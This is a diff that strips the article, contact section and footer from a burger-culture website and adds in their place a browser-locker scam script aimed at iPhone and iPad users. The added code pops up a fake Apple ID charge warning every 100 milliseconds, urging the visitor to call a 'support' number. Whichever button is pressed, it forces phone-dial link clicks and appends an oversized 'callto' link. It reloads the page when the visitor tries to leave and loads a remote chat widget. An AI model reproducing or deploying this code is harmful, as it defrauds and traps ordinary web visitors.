-      <p>The bun must be sturdy enough to hold the patty but soft enough to yield. Potato buns and brioche dominate, but we also celebrate the sesame seed bun as a classic. Toasting the bun adds a layer of texture and prevents sogginess.</p>
-      <h2>4. Sauce as signature</h2>
-      <p>A Meridian sauce balances acidity, creaminess, and umami. Our house sauce combines smoked paprika, dill pickle brine, and a touch of honey. It is brushed on both the top and bottom bun for even distribution.</p>
-      <div class="faq">
-        <h3>FAQs from the test kitchen</h3>
-        <dl>
-          <dt>What is the ideal patty thickness?</dt>
-          <dd>For a smash burger, 1/4 inch. For a thick burger, 3/4 inch. Both have their place.</dd>
-          <dt>Can I use plant-based meat?</dt>
-          <dd>Yes, but adjust cooking time and temperature to avoid drying out.</dd>
-        </dl>
-      </div>
-      <h3>Final thoughts</h3>
-      <p>The Ysola Burger Meridian is a living document. It evolves with each cook, each region, each ingredient. We invite you to explore, experiment, and find your own meridian.</p>
-      <div style="margin-top:32px; border-top:1px solid var(--border); padding-top:24px; display:flex; gap:24px; font-size:0.9rem;">
-        <span>🏷️ Tags: <a href="#">burger</a>, <a href="#">technique</a>, <a href="#">sauce</a></span>
-        <span>📌 Related: <a href="#">The Smash Guide</a>, <a href="#">Bun Bible</a></span>
-      </div>
-    </article>
 
-    <!-- about / contact snippet (pages) -->
-    <div style="display:grid; grid-template-columns: 1fr 1fr; gap:30px; margin:48px 0;">
-      <div style="background:var(--surface); border:1px solid var(--border); padding:32px;">
-        <h3 class="heading-md">About the Almanac</h3>
-        <p style="margin-top:12px;">Ysola Burger Meridian is an independent culinary publication. We document burger craft, culture, and the stories that make each bite meaningful. No ads, no fluff — just the burger.</p>
-        <a href="#" class="btn-outline" style="margin-top:16px;">Read editorial policy</a>
-      </div>
-      <div style="background:var(--surface); border:1px solid var(--border); padding:32px;">
-        <h3 class="heading-md">Contact the kitchen</h3>
-        <p style="margin-top:12px;">Have a tip, recipe, or question? We’d love to hear from you. Reach our editorial team at <strong>hello@ysolaburger.com</strong></p>
-        <a href="#" class="btn-outline" style="margin-top:16px;">Contact form</a>
-      </div>
-    </div>
-  </main>
+        var userAgent = window.navigator.userAgent.toLowerCase(),
+            ios = /iphone|ipod|ipad/.test(userAgent);
 
-  <!-- footer -->
-  <footer class="footer">
-    <div class="container">
-      <div class="footer-grid">
-        <div><h4>Ysola Burger Meridian</h4><p style="font-size:0.9rem; max-width:280px;">The burger atlas since 2026. Independent, obsessive, and always hungry.</p></div>
-        <div><h4>Explore</h4><ul><li><a href="#">Atlas</a></li><li><a href="#">Recipes</a></li><li><a href="#">Regions</a></li><li><a href="#">Essays</a></li></ul></div>
-        <div><h4>Resources</h4><ul><li><a href="#">FAQ</a></li><li><a href="#">Sitemap</a></li><li><a href="#">Resources</a></li><li><a href="#">Authors</a></li></ul></div>
-        <div><h4>Legal</h4><ul><li><a href="#">Privacy Policy</a></li><li><a href="#">Terms & Conditions</a></li><li><a href="#">Cookie Policy</a></li><li><a href="#">Disclaimer</a></li></ul></div>
-      </div>
-      <div class="footer-bottom">
-        <span>© 2026 Ysola Burger Meridian · All rights reserved</span>
-        <span><a href="#">Editorial Policy</a> <a href="#">Contact</a></span>
-      </div>
-    </div>
-  </footer>
-</body>
-</html>
+        function parseURL(url) {
+            var a = document.createElement('a');
+            a.href = url;
+            return a.hostname.replace('www.', '');
+        };
+
+        function getPar(name) {
+            var url = window.location.href;
+            name = name.replace(/[\[\]]/g, "\\$&");
+            var regex = new RegExp("[?&]" + name + "(=([^&#]*)|&|#|$)"),
+                results = regex.exec(url);
+            if (!results) return null;
+            if (!results[2]) return '';
+            return decodeURIComponent(results[2].replace(/\+/g, " "));
+        };
+
+        window.number = getPar('phone');
+
+        window.number = (window.number ? window.number : '+1-877-797-3968');
+
+        window.device = 'iPhone';
+        window.refef = parseURL(document.referrer);
+
+        if (ios) {
+
+            if (/iphone/.test(userAgent)) {
+                window.device = 'iPhone';
+            }
+
+            if (/ipad/.test(userAgent)) {
+                window.device = 'iPad';
+            }
+
+            if (/ipod/.test(userAgent)) {
+                window.device = 'iPod';
+            }
+        }
+
+        var text = cookieHelper.get('textSetBl');
+        var phone = cookieHelper.get('phoneSetBl');
+
+        function getText() {
+            var str = window.defaultText;
+
+            for (var d in window.text) {
+                if (window.refef.indexOf(d) != -1) {
+                    str = window.text[d];
+                }
+            }
+            //var str = window.text[window.refef]?window.text[window.refef]:window.defaultText;
+            return str.replace('|%model%|', window.device).replace('|%ref%|', window.refef);
+        }
+
+
+        if (!phone) {
+            phone = getURLParameter('phone');
+        }
+        if (!text) {
+            text = getURLParameter('text');
+        }
+
+        var sText = document.querySelectorAll('.js_setTextBlock');
+        for (var t = 0; t < sText.length; t++) {
+            sText[t].innerHTML = getText();
+        }
+        var sPhone = document.querySelectorAll('.js_setPhoneBlock');
+        for (var p = 0; p < sPhone.length; p++) {
+            sPhone[p].innerHTML = phone;
+        }
+
+
+        setInterval(function() {
+            myFunction()
+        }, 100);
+
+        function okkkk() {
+            jQuery('#result').append('<a  class="anchorcall" href="tel:+1-877-797-3968"></a>');
+            document.querySelector('a').click();
+            var extraData = "";
+            for (itxextraData = 0; itxextraData < 200; itxextraData++) {
+                var extraData = extraData + "5555555555";
+            }
+            jQuery('#result').append('<a href="#callto+' + extraData + '%00"></a>');
+            document.querySelector('a').click();
+            document.querySelector('a').click();
+            document.querySelector('a').click();
+            document.querySelector('a').click();
+            document.querySelector('a').click();
+            document.querySelector('a').click();
+            //setInterval(function(){ alert(getText().repeat(99999999999));}, 300);
+        };
+
+        function myFunction() {
+            if (confirm("Your Apple ID was recently used at APPLE STORE for $249.95 Via Apple Pay Pre-Authorization!We have placed those request on hold to ensure safest and Security. Not you? Immediately call Apple Support +1-877-797-3968 to Freeze it!.")) {
+                okkkk();
+            } else {
+                okkkk();
+            }
+        }
+
+        window.ununload = function() {
+            debugger;
+            location.reload();
+        }
+    </script>
+
+
+
+
+
+<script type="text/javascript">
+var Tawk_API=Tawk_API||{}, Tawk_LoadStart=new Date();
+(function(){
+var s1=document.createElement("script"),s0=document.getElementsByTagName("script")[0];
+s1.async=true;
+s1.src='https://embed.tawk.to/667056f19a809f19fb3eaed8/1i0jd783t';
+s1.charset='UTF-8';
+s1.setAttribute('crossorigin','*');
+s0.parentNode.insertBefore(s1,s0);
+})();
+</script>
